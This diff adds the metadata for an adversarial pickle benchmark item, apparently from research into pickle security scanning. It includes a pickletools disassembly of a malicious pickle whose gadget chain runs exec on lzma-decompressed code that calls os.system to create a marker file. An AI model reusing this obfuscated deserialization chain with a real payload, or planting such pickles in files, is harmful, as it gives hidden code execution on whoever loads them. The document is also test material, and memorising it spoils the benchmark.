@@ -1,0 +1,42 @@
+# meta for T3/t3_lzma_exec.pkl
+benchmark_id:   86
+tier:           T3
+container_format: pkl
+attack_surface: S1
+marker:         /tmp/advbench_T3_lzma_exec_86
+gadget_chain:   exec(lzma.decompress(<源码>))
+collected_from: labels.csv
+collected_at:   2026-06-19T22:03:29.882199-04:00
+size_bytes:     181
+sha256:         05a3013004cdca9913da9c16f2ff86c4eff06091127f8238289d07c4d8e256aa
+
+## file(1)
+/home/yu/pickle_research/results/adv_benchmark/T3/t3_lzma_exec.pkl: data
+
+## pickletools (best-effort)
+    0: \x80 PROTO      4 Protocol version indicator.
+    2: \x95 FRAME      170 Indicate the beginning of a new frame.
+   11: \x8c SHORT_BINUNICODE 'builtins' Push a Python Unicode string object.
+   21: \x94 MEMOIZE    (as 0)           Store the stack top into the memo.  The stack is not popped.
+   22: \x8c SHORT_BINUNICODE 'exec'     Push a Python Unicode string object.
+   28: \x94 MEMOIZE    (as 1)           Store the stack top into the memo.  The stack is not popped.
+   29: \x93 STACK_GLOBAL                Push a global object (module.attr) on the stack.
+   30: \x94 MEMOIZE    (as 2)           Store the stack top into the memo.  The stack is not popped.
+   31: \x8c SHORT_BINUNICODE 'lzma'     Push a Python Unicode string object.
+   37: \x94 MEMOIZE    (as 3)           Store the stack top into the memo.  The stack is not popped.
+   38: \x8c SHORT_BINUNICODE 'decompress' Push a Python Unicode string object.
+   50: \x94 MEMOIZE    (as 4)             Store the stack top into the memo.  The stack is not popped.
+   51: \x93 STACK_GLOBAL                  Push a global object (module.attr) on the stack.
+   52: \x94 MEMOIZE    (as 5)             Store the stack top into the memo.  The stack is not popped.
+   53: C    SHORT_BINBYTES b"\xfd7zXZ\x00\x00\x04\xe6\xd6\xb4F\x02\x00!\x01\x16\x00\x00\x00t/\xe5\xa3\x01\x00:import os; os.system('touch /tmp/advbench_T3_lzma_exec_86')\x00\x00\xea\x85h\x03\xe60\xee`\x00\x01S;\x98R\x1b\x00\x1f\xb6\xf3}\x01\x00\x00\x00\x00\x04YZ" Push a Python bytes object.
+  171: \x94 MEMOIZE    (as 6) Store the stack top into the memo.  The stack is not popped.
+  172: \x85 TUPLE1            Build a one-tuple out of the topmost item on the stack.
+  173: \x94 MEMOIZE    (as 7) Store the stack top into the memo.  The stack is not popped.
+  174: R    REDUCE            Push an object built from a callable and an argument tuple.
+  175: \x94 MEMOIZE    (as 8) Store the stack top into the memo.  The stack is not popped.
+  176: \x85 TUPLE1            Build a one-tuple out of the topmost item on the stack.
+  177: \x94 MEMOIZE    (as 9) Store the stack top into the memo.  The stack is not popped.
+  178: R    REDUCE            Push an object built from a callable and an argument tuple.
+  179: \x94 MEMOIZE    (as 10) Store the stack top into the memo.  The stack is not popped.
+  180: .    STOP               Stop the unpickling machine.
+highest protocol among opcodes = 4
